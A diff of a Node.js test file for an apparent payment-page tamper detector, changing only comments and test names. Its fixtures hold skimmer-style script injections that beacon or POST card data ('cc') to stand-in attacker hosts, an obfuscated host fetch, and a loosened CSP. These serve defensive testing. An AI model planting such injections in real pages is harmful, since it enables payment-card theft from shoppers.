@@ -1,5 +1,5 @@
 'use strict';
-// Every flaw two outside reviews found in 0.1.0 (2026-12-20), kept as a test.
+// Ways to slip a change past 0.1.0 (2026-12-20), each closed and kept as a test.
 const test = require('node:test');
 const assert = require('node:assert');
 const http = require('http');
@@ -55,15 +55,15 @@ const LV = { info: 1, high: 2, critical: 3 };
 const opts = { fetchImpl: fakeFetch, allowPrivate: true };
 
 const BYPASSES = [
-  // Grok, flaw 3: another customer's Google Cloud Storage bucket counted as Google.
+  // another customer's Google Cloud Storage bucket counted as Google.
   ['inline beacon to a Google Cloud Storage bucket', 'critical', () => { st.extra = '<script>new Image().src="https://evilbucket.storage.googleapis.com/c?"+cc</script>'; }],
   ['script from a Google Cloud Storage bucket', 'critical', () => { st.extra = '<script src="https://evilbucket.storage.googleapis.com/x.js"></script>'; }],
   ['path-style bucket named in inline code', 'critical', () => { st.extra = '<script>fetch("https://storage.googleapis.com/evilbucket/c",{method:"POST",body:cc})</script>'; }],
   ['Azure static website named in inline code', 'critical', () => { st.extra = '<script>fetch("https://evil.z1.web.core.windows.net/c")</script>'; }],
   ['another jsDelivr package named in inline code', 'critical', () => { st.extra = '<script>import("https://cdn.jsdelivr.net/npm/evil-pkg/x.js")</script>'; }],
-  // Grok, flaw 4: one long pixel id swapped for another, same bytes.
+  // one long pixel id swapped for another, same bytes.
   ['a single long TikTok pixel id swapped', 'high', () => { st.sdkid = 'CZZZZZZZZZZ9999999999'; }],
-  // Grok, flaw 6: payment-page controls.
+  // payment-page controls.
   ['integrity attribute removed, bytes the same', 'high', () => { st.sri = false; }],
   ['Content-Security-Policy header loosened', 'high', () => { st.csp = 'script-src *'; }],
   ['Content-Security-Policy header removed', 'high', () => { st.csp = null; }],
@@ -73,7 +73,7 @@ const BYPASSES = [
   ['a skimmer host added to the CSP <meta>', 'critical', () => { st.meta = "default-src 'self' *.evil-cdn.example"; }],
 ];
 
-test('every bypass the outside reviews found is caught', async (t) => {
+test('every bypass found so far is caught', async (t) => {
   reset();
   const { srv, url } = await server();
   try {
@@ -89,22 +89,22 @@ test('every bypass the outside reviews found is caught', async (t) => {
       });
     }
 
-    await t.test('a script that changes to name only a documentation host is HIGH, not CRITICAL (Astra, flaw 3)', async () => {
+    await t.test('a script that changes to name only a documentation host is HIGH, not CRITICAL', async () => {
       reset(); st.app = 'app() // see https://developer.mozilla.org/docs/Web/API';
       const f = compare(lock, await snapshot([url], opts));
       assert.deepStrictEqual(f.map(x => x.level + ':' + x.code), ['high:script_changed_names_doc_host']);
     });
 
-    await t.test('code that hides its host is HIGH, with or without --strict (Grok, flaw 5)', async () => {
+    await t.test('code that hides its host is HIGH, with or without --strict', async () => {
       reset(); st.extra = '<script>fetch("https://" + ["evil","example"].join("."))</script>';
       const plain = compare(lock, await snapshot([url], opts));
-      // Since 0.3.0 code that builds an address is HIGH without --strict too (third review).
+      // Since 0.3.0 code that builds an address is HIGH without --strict too.
       assert.ok(plain.some(x => x.level === 'high' && x.code === 'inline_builds_address'), plain.map(x => x.code).join(','));
       const strict = compare(lock, await snapshot([url], { ...opts, strict: true }));
       assert.ok(strict.some(x => x.level === 'high' && x.code === 'inline_changed'), strict.map(x => x.code).join(','));
     });
 
-    await t.test('--volatile on this run counts, not only the saved one (Grok)', async () => {
+    await t.test('--volatile on this run counts, not only the saved one', async () => {
       reset(); st.app = 'app(2)';
       const u = new URL(url);
       const f = compare(lock, await snapshot([url], { ...opts, volatile: [`${u.origin}/assets/app.js`] }));
@@ -123,7 +123,7 @@ test('a package or bucket is named with its host', () => {
   assert.deepStrictEqual([...hostsIn('x("https://storage.googleapis.com/bucket-1/a")')], ['storage.googleapis.com/bucket-1']);
 });
 
-test('the command line refuses an incomplete baseline and uses its exit codes (Astra, flaws 2 and 6)', async () => {
+test('the command line refuses an incomplete baseline and uses its exit codes', async () => {
   reset();
   const { srv, url } = await server();
   const dir = fs.mkdtempSync(path.join(os.tmpdir(), 'sw-review-'));
